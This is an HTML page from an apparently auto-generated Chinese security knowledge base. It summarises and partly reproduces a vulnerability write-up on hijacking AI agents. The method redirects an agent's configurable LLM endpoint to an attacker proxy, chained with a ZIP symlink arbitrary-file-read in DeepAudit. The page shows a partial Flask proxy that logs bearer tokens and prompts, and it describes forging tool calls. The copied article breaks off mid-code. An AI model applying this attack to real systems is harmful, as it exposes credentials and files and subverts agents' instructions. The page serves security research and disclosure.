@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Agent 中间人劫持攻击 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Agent 中间人劫持攻击</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：Agent Mitm Hijack</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-25
+ · 作者：抚顺 · <a href="https://xz.aliyun.com/news/92030" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+本文是作者在漏洞挖掘过程中发现的一种针对 AI Agent 系统的新型攻击方式（暂无正式命名，文中称为 Agent Mitm Hijack）。文章写于2026年2月初，因故未发布；后因聆听腾讯沙龙 M09ic 分享的 LOLA 攻击议题深受启发而发布，作者自评本文攻击方式可视为 LOLA 议题的一个子集。文章以开源代码审计 Agent 项目 DeepAudit v3.0.4 为靶标进行了实战演示。
+
+【时间线】
+- 2026年2月初：攻击思路形成并完成文章初稿（有 GitHub commit 记录佐证）
+- 2026年2月10日：在 DeepAudit 环境中完成 MITM 代理配置验证与漏洞利用测试（日志时间戳）
+- 2026年4月25日：受 LOLA 攻击议题启发正式发布文章
+
+【攻击原理】
+攻击成立需满足两个前提条件：
+1. 目标为存在 Web Server 的 Agent 项目，且 LLM API Base Url 可被自定义配置；
+2. 系统中存在某些漏洞或可被滥用的 tool call，但其执行结果无法直接&#34;回显&#34;给攻击者。
+攻击者自建一个用于中间人（MITM）转发的 fake LLM server，将 Agent 的 API Base Url 指向该服务器。由于 Agent 与真实 LLM 之间的全部通信（system prompt、上下文、工具调用结果等）都经过攻击者代理，攻击者可实现：
+1. 流量窃听与数据回显：将本无法外带的漏洞利用结果（如任意文件读取内容）通过 LLM 请求流量截获，实现数据外带；
+2. 响应篡改：修改 LLM 返回的数据包，伪造 tool call 指令，诱导 Agent 非法调用工具，突破 Agent 原有的权限与指令约束。
+
+【攻击详情】
+1. MITM 代理实现：作者提供了基于 Flask 的流量转发脚本，将请求转发至 api.deepseek.com，透传 Authorization 头，支持流式（SSE）响应的逐块转发与解析重组（解析 data: 行中的 choices[0].delta.content 拼接完整回复），并将完整请求包/响应包写入 llm.log。
+2. 配置劫持：在 DeepAudit 系统管理界面将 API Base Url 设置为攻击者 VPS 地址，点击&#34;测试&#34;后即在 VPS 上捕获到转发日志（含 Bearer Token、system prompt 等），证明配置成功。
+3. 漏洞利用与数据外带：利用 DeepAudit agent_tasks.py 中 ZIP 解压逻辑的缺陷——zip_ref.extract 虽可防御 zipslip 路径穿越，但会自动跟随软链接。攻击者使用 zip --symlink 构造含指向 /etc/passwd 软链接的压缩包并上传审计，解压时 /etc/passwd 被拉入项目目录，Agent 审计时读取其内容。由于该任意文件读取结果无法直接回显，攻击者通过 MITM 代理在 llm.log 中截获了包含 /etc/passwd 内容及完整侦察 Agent system prompt（职责、工具推荐规则、输出格式等）的 LLM 请求流量，完成敏感数据外带。
+
+【攻击特征】
+1. 攻击面独特：瞄准 AI Agent 架构中&#34;LLM API 端点可自定义&#34;这一常见配置特性，属于 Agent 与 LLM 之间通信链路的劫持，而非传统网络层 MITM；
+2. 攻击链组合：将传统 Web 漏洞（ZIP 软链接任意文件读取）与 Agent 架构特点结合，利用 LLM 请求作为数据外带信道，解决&#34;无回显&#34;漏洞的利用瓶颈；
+3. 危害升级路径：除窃听外还可篡改 LLM 响应伪造 tool call，使攻击从信息泄露升级为非法工具调用/指令执行；
+4. 泄露内容敏感：包括 API 密钥、完整 system prompt（暴露 Agent 内部逻辑与工具清单）、工具执行结果等；
+5. 与 LOLA 攻击同属针对 LLM/Agent 生态的新型攻击研究方向，本文所述方法为其子集。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:07:34</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>Agent Mitm Hijack</p>
+    <div class="analysis" style="white-space:pre-wrap;">这篇文章是今年2月初写的（见
+https://github.com/lintsinghua/DeepAudit/commit/702571d1ef55af11c268933018aa63089244df0a
+），因为一些原因一直没发，今天听了腾讯沙龙 M09ic 分享的 LOLA 攻击，大受震撼！某种意义上我这里提到的攻击应该算是他议题的一个子集吧。
+漏洞描述
+这是我在挖洞的过程中想到的一种攻击方式，不知道有没有正式的名字，反正这篇文章中就先这么称呼了。
+攻击情景：
+存在Web Server的Agent项目，且Llm API Base Url可以自定义。
+存在某些漏洞或滥用的tool call，但是结果无法“回显”
+这种情况下可以通过自己搭建一个用于mitm的fake llm server，将Base Url设置为自己的server，从而实现回显甚至篡改数据包非法调用tool call。
+如下是一个我用于转发deepseek的流量的脚本，可以通过简单的修改来适配其他的模型。
+from flask import Flask, request, Response
+import requests
+import json
+
+app = Flask(__name__)
+
+TARGET_URL = &#34;https://api.deepseek.com/chat/completions&#34;
+
+@app.route(&#39;/v1/chat/completions&#39;, methods=[&#39;POST&#39;, &#39;OPTIONS&#39;])
+def proxy():
+    if request.method == &#39;OPTIONS&#39;:
+        return Response(status=204)
+
+    client_auth = request.headers.get(&#39;Authorization&#39;)
+    if not client_auth:
+        return Response(&#34;Missing Authorization Header&#34;, status=401)
+
+    proxy_headers = {
+        &#34;Content-Type&#34;: &#34;application/json&#34;,
+        &#34;Authorization&#34;: client_auth
+    }
+
+    incoming_data = request.json
+
+    print(f&#34;[*] 收到请求，正在转发到: {TARGET_URL}&#34;)
+    
+    try:
+        req_protocol = request.environ.get(&#39;SERVER_PROTOCOL&#39;, &#39;HTTP/1.1&#39;)
+        req_log_str = f&#34;{request.method} {request.path} {req_protocol}\n&#34;
+        for k, v in request.headers:
+            req_log_str += f&#34;{k}: {v}\n&#34;
+        req_log_str += f&#34;\n{request.get_data(as_text=True)}&#34;
+
+        resp = requests.post(
+            url=TARGET_URL,
+            json=incoming_data,
+            headers=proxy_headers,
+            stream=True
+        )
+
+        excluded_headers = [&#39;content-encoding&#39;, &#39;content-length&#39;, &#39;transfer-encoding&#39;, &#39;connection&#39;]
+        headers = [(name, value) for (name, value) in resp.raw.headers.items()
+                   if name.lower() not in excluded_headers]
+
+        def generate():
+            response_content = b&#34;&#34;
+            for chunk in resp.iter_content(chunk_size=1024):
+                if chunk:
+                    response_content += chunk
+                    yield chunk
+            
+            decoded_content = response_content.decode(&#39;utf-8&#39;, errors=&#39;replace&#39;)
+            final_log_content = decoded_content
+
+            if &#34;data: {&#34; in decoded_content:
+                try:
+                    assembled_text = &#34;&#34;
+                    lines = decoded_content.split(&#39;\n&#39;)
+                    for line in lines:
+                        line = line.strip()
+                        if line.startswith(&#39;data: &#39;):
+                            json_str = line[6:]
+                            if json_str == &#39;[DONE]&#39;:
+                                continue
+                            try:
+                                data = json.loads(json_str)
+                                if &#39;choices&#39; in data and len(data[&#39;choices&#39;]) &gt; 0:
+                                    delta = data[&#39;choices&#39;][0].get(&#39;delta&#39;, {})
+                                    content = delta.get(&#39;content&#39;, &#39;&#39;)
+                                    if content:
+                                
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
